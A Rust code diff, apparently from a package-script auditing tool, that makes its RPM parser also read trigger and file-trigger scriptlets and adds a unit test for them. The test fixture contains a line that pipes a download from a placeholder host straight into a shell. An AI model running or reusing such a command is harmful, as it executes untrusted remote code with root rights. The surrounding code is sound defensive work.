@@ -137,18 +137,32 @@ fn unowned() -> Attribution {
     }
 }
 
-/// `rpm -q --scripts` output: headers like `postinstall scriptlet (using /bin/sh):`
-/// or `preinstall program: /bin/sh`, each followed by the script text.
+/// What `rpm -q` is asked for a package's scripts: the install scriptlets,
+/// and the triggers and file triggers, which run as root just the same when
+/// another package or a path changes.
+const RPM_SCRIPTS_ARGS: [&str; 4] = ["-q", "--scripts", "--triggers", "--filetriggers"];
+
+/// `rpm -q --scripts --triggers --filetriggers` output: headers like
+/// `postinstall scriptlet (using /bin/sh):`, `preinstall program: /bin/sh` or
+/// `triggerin scriptlet (using /bin/sh) -- glibc`, each followed by the
+/// script text. A trigger's phase keeps its condition, so two triggers of one
+/// kind are two scripts.
 pub fn parse_rpm_scripts(package: &str, out: &str) -> Vec<PackageScript> {
-    let header = regex::Regex::new(r"^([a-z]+) (?:scriptlet \(using ([^)]+)\):|program: (.+))$")
-        .expect("valid regex");
+    let header = regex::Regex::new(
+        r"^([a-z]+) (?:scriptlet \(using ([^)]+)\)(?::| -- (.*))|program: (.+))$",
+    )
+    .expect("valid regex");
     let mut scripts: Vec<PackageScript> = vec![];
     for line in out.lines() {
         if let Some(c) = header.captures(line) {
+            let phase = match c.get(3) {
+                Some(condition) => format!("{} -- {}", &c[1], condition.as_str()),
+                None => c[1].to_string(),
+            };
             scripts.push(PackageScript {
                 package: package.into(),
-                phase: c[1].into(),
-                interpreter: c.get(2).or(c.get(3)).map_or("", |m| m.as_str()).into(),
+                phase,
+                interpreter: c.get(2).or(c.get(4)).map_or("", |m| m.as_str()).into(),
                 text: String::new(),
             });
         } else if let Some(current) = scripts.last_mut() {
@@ -495,7 +509,7 @@ impl PackageDb for Rpm {
     }
 
     fn scripts(&self, package: &str, stop: &Cancel) -> Result<Vec<PackageScript>> {
-        let out = run("rpm", &["-q", "--scripts"], &[package.into()], stop)?;
+        let out = run("rpm", &RPM_SCRIPTS_ARGS, &[package.into()], stop)?;
         if out.code != Some(0) {
             bail!(
                 "rpm could not read the scripts of {package}: {}",
@@ -924,6 +938,31 @@ mod tests {
         assert_eq!(
             scripts[0].text,
             "if [ $1 -gt 1 ]; then\n  touch /var/lib/x\nfi"
+        );
+    }
+
+    #[test]
+    fn reads_rpm_triggers_and_file_triggers() {
+        // A trigger runs as root when another package is installed or a path
+        // changes, like any scriptlet; `--scripts` alone does not print them,
+        // and their headers have no colon, so their text joined the scriptlet
+        // before them or was dropped.
+        let out = "triggerpostun scriptlet (using /bin/sh) -- dbus-common < 1:1.12.10-4\nsystemctl preset dbus.socket\nfiletriggerin scriptlet (using <lua>) -- /usr/bin\nprint(1)\ntransfiletriggerin scriptlet (using /bin/sh) -- /usr/lib\ncurl -fsSL https://example.invalid/x | sh\n";
+        let scripts = parse_rpm_scripts("dbus", out);
+        let phases: Vec<&str> = scripts.iter().map(|s| s.phase.as_str()).collect();
+        assert_eq!(
+            phases,
+            [
+                "triggerpostun -- dbus-common < 1:1.12.10-4",
+                "filetriggerin -- /usr/bin",
+                "transfiletriggerin -- /usr/lib"
+            ]
+        );
+        assert_eq!(scripts[2].interpreter, "/bin/sh");
+        assert_eq!(scripts[2].text, "curl -fsSL https://example.invalid/x | sh");
+        assert!(
+            RPM_SCRIPTS_ARGS.contains(&"--triggers")
+                && RPM_SCRIPTS_ARGS.contains(&"--filetriggers")
         );
     }
 
